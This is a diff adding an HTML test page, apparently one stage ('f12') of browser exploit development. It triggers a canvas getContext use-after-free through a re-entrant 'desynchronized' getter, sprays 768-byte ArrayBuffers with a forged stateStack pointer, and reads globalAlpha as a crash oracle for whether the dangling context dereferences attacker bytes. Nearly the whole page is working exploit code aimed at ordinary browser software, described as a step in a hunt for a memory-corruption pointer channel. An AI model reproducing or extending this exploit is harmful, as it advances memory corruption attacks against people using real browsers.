@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>f12 — AB(768) reclaim + stateStack deref oracle on 14.23</title>
+<style>
+  html, body { margin: 0; background: #0b0f14; color: #c8e6c9; font: 13px/1.5 ui-monospace, Menlo, Consolas, monospace; }
+  #wrap { padding: 12px; }
+  button { font: inherit; padding: 10px 22px; background: #063; color: #cfc; border: 1px solid #0a6; border-radius: 6px; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h2>f12 — AB(768) reclaim, then does the dangling ctx deref OUR bytes?</h2>
+  <p>Chapter step 1 of the pointer-channel hunt. Trigger: f11 desync spelling
+     (55/55 on 14.23). Layout (gl0ry/galberik convention): ctx slot 768 B,
+     stateStack Vector ptr @+112, cap u32 @+120, size u32 @+124; reading
+     <code>ctx.globalAlpha</code> derefs stateStack.buffer[size-1] + 0 = an 8-byte
+     read at the forged address. Arms pick one reclaim+forge pattern per load;
+     a SEGV kills the page <em>after</em> the START beacon, so the log itself is
+     the oracle. <b>arm A</b>: AB(768) spray, +112=0x4141414141, cap=1,size=1 →
+     crash expected IF reclaim+forge works. <b>arm B</b>: no reclaim spray →
+     stale read, no crash (baseline). <b>arm C</b>: same forge but cap=0,size=0 →
+     if the empty-stack guard consults our bytes, no crash (proves cap/size are
+     ours too).</p>
+  <button id="run" type="button">RUN f12 (arm from ?arm=, default A)</button>
+  <pre id="out">idle</pre>
+</div>
+<script>
+'use strict';
+var out = document.getElementById('out');
+function B(s) {
+  try { new Image().src = '/beacon/F12-' + encodeURIComponent(String(s).slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+  out.textContent += s + '\n';
+}
+function setU64(dv, off, lo, hi) { dv.setUint32(off, lo, true); dv.setUint32(off + 4, hi, true); }
+function run() {
+  out.textContent = '';
+  var m = /[?&]arm=([ABC])/.exec(location.search);
+  var arm = m ? m[1] : 'A';
+  B('F12-START arm=' + arm);
+
+  /* ---- trigger: f11 desync spelling ---- */
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var inner = null, runs = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    configurable: true,
+    get: function () {
+      runs++;
+      if (runs === 1) inner = c.getContext('2d');
+      return false;
+    }
+  });
+  var outer = null;
+  try { outer = c.getContext('2d', opts); } catch (e) { outer = null; }
+  if (!inner || outer === inner) { B('F12-NO-UAF ' + JSON.stringify({ runs: runs })); return; }
+  B('F12-UAF ok');
+
+  /* ---- reclaim phase ---- */
+  if (arm === 'A' || arm === 'C') {
+    // flush recent deallocs so the next 768 B allocs are fresh (gl0ry v650 discipline)
+    for (var f = 0; f < 600; f++) new ArrayBuffer(16);
+    var abs = [];
+    for (var i = 0; i < 200; i++) {
+      var ab = new ArrayBuffer(768);
+      var dv = new DataView(ab);
+      // stateStack Vector @+112: garbage unmapped buffer ptr
+      setU64(dv, 112, 0x41414141, 0x00000041);
+      if (arm === 'A') { dv.setUint32(120, 1, true); dv.setUint32(124, 1, true); }
+      else { dv.setUint32(120, 0, true); dv.setUint32(124, 0, true); }
+      abs.push(ab);
+    }
+    B('F12-SPRAY ' + abs.length);
+  } else {
+    B('F12-SPRAY 0 (baseline)');
+  }
+
+  /* ---- the oracle read: derefs stateStack.buffer from (possibly) our bytes ---- */
+  var ga = null, lw = null, err = null;
+  try { ga = inner.globalAlpha; lw = inner.lineWidth; }
+  catch (e) { err = String(e).slice(0, 120); }
+  B('F12-RESULT arm=' + arm + ' ' + JSON.stringify({ ga: ga, lw: lw, err: err }));
+  B('F12-DONE arm=' + arm);
+}
+document.getElementById('run').addEventListener('click', run);
+B('F12-READY arm-default=A');
+</script>
+</body>
+</html>
